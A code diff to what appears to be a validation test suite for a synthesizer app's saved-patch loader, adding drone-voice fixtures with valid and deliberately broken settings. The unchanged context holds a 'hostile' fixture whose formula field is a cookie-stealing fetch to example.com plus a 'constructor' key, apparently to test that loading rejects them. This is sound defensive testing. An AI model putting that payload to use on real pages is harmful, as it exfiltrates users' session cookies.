@@ -51,6 +51,9 @@ for (const [what, [why, text]] of Object.entries(refused)) need(said(F.readPatch
 for (const [what, [why, text]] of Object.entries(refusedLinks)) { const web = said(await L.readLink(text)); need(web === why, `${what}: the web says ${web}`); }
 
 const adsr = (n, one = { attack: 0.5, decay: 0.2, sustain: 0.5, release: 1 }) => Array.from({ length: n }, () => one);
+const droneVoices = (n) => Array.from({ length: n }, (_, i) => ({ type: ['triangle', 'bell'][i % 2], freq: 110 * (i + 1), volume: 0.4, detune: 3 * i, pan: 0, adsr: adsr(1)[0] }));
+// As an older save has them: no rate and no cables.
+const dials = Object.fromEntries(['timbre', 'tone', 'decay', 'hold', 'body', 'drift', 'space', 'size', 'shimmer', 'echo', 'echoTime', 'echoFeedback'].map(k => [k, 0.3]));
 const given = {
   hostile: { bpm: 91, formulaX: 'fetch("https://example.com/" + document.cookie)', formulaY: 'w/', qMod: 1e9, baseFreq: 'loud', adsr: adsr(10000, {}), enabledVoices: [true], rack: { model: 'constructor' }, constructor: 1 },
   'out of range': { baseFreq: -5, glide: 1e300, scanCenterX: 7, triggerThreshold: -1, rootNoteIndex: 99, changeAmount: 0 },
@@ -60,6 +63,8 @@ const given = {
   'a formula too long': { formulaX: `w/2${' '.repeat(2000)}`, formulaY: 'h/2', bpm: 79 },
   'effects': { characterEffect: 'drive', characterParams: { drive: 0.2, tone: 4, stranger: 0.5 }, movementEffect: 'nonsense', movementParams: { rate: 'fast' }, diffusionEffect: 'space', diffusionParams: [1], textureParams: { on: true }, patchName: 'Deep Sea Echo' },
   'made from no shipped patch': { patchName: null, bpm: 81 },
+  'a drone': { isDroneEnabled: true, droneVoices: droneVoices(4), droneRack: dials, droneLfoTarget: 'pan', droneLfoAmount: 1, dronePreset: 'Crystal Caves' },
+  'a drone, its parts wrong': { isDroneEnabled: 1, droneVoices: [...droneVoices(3), { ...droneVoices(1)[0], adsr: {} }], droneRack: { ...dials, tone: 'dark' }, droneLfoTarget: 'nonsense', droneFilterCutoff: 1e9, droneMovementEffect: 'phaser', droneMovementParams: { rate: 3 } },
   'a rack, part of it': { rack: { model: 'bell', bed: 'none', timbre: 0.5 }, bpm: 80 },
 };
 const cutDown = Object.fromEntries(Object.entries(given).map(([what, data]) => {
